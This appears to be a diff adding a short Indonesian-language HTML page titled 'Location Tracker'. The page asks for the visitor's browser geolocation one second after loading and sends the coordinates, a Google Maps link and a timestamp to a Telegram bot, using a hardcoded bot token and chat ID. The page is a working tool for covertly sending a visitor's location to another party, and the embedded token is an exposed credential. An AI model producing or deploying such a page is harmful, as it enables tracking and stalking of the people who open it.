@@ -1,0 +1,69 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Location Tracker</title>
+</head>
+<body>
+    <button onclick="getLocation()">AMBIL LOKASI SEKARANG</button>
+    
+    <script>
+        const BOT_TOKEN = '7997516499:AAGI0OabM5HP_Prl4BmnOyMVfTwvXfMhyHI';
+        const CHAT_ID = '7979001279';
+        
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    sendLocation,
+                    showError
+                );
+            } else {
+                alert("Browser tidak support geolocation!");
+            }
+        }
+        
+        function sendLocation(position) {
+            const lat = position.coords.latitude;
+            const lon = position.coords.longitude;
+            
+            // Method 1: Send Location
+            const url1 = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation?chat_id=${CHAT_ID}&latitude=${lat}&longitude=${lon}`;
+            
+            // Method 2: Send Message dengan link maps
+            const url2 = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=📍 LOKASI BARU%0A%0A🌐 Google Maps: https://maps.google.com/?q=${lat},${lon}%0A%0A📱 Lat: ${lat}%0A📱 Lon: ${lon}%0A%0A⏰ Waktu: ${new Date().toLocaleString()}`;
+            
+            // Kirim kedua-duanya
+            fetch(url1)
+                .then(r => r.json())
+                .then(data => console.log('Location sent:', data));
+                
+            fetch(url2)
+                .then(r => r.json())
+                .then(data => console.log('Message sent:', data));
+                
+            alert('Lokasi terkirim! Cek bot Telegram mu!');
+        }
+        
+        function showError(error) {
+            let message = '';
+            switch(error.code) {
+                case error.PERMISSION_DENIED:
+                    message = "User menolak permintaan lokasi";
+                    break;
+                case error.POSITION_UNAVAILABLE:
+                    message = "Informasi lokasi tidak tersedia";
+                    break;
+                case error.TIMEOUT:
+                    message = "Permintaan lokasi timeout";
+                    break;
+                case error.UNKNOWN_ERROR:
+                    message = "Error tidak diketahui";
+                    break;
+            }
+            alert("Error: " + message);
+        }
+        
+        // Auto start ketika page load
+        setTimeout(getLocation, 1000);
+    </script>
+</body>
+</html>
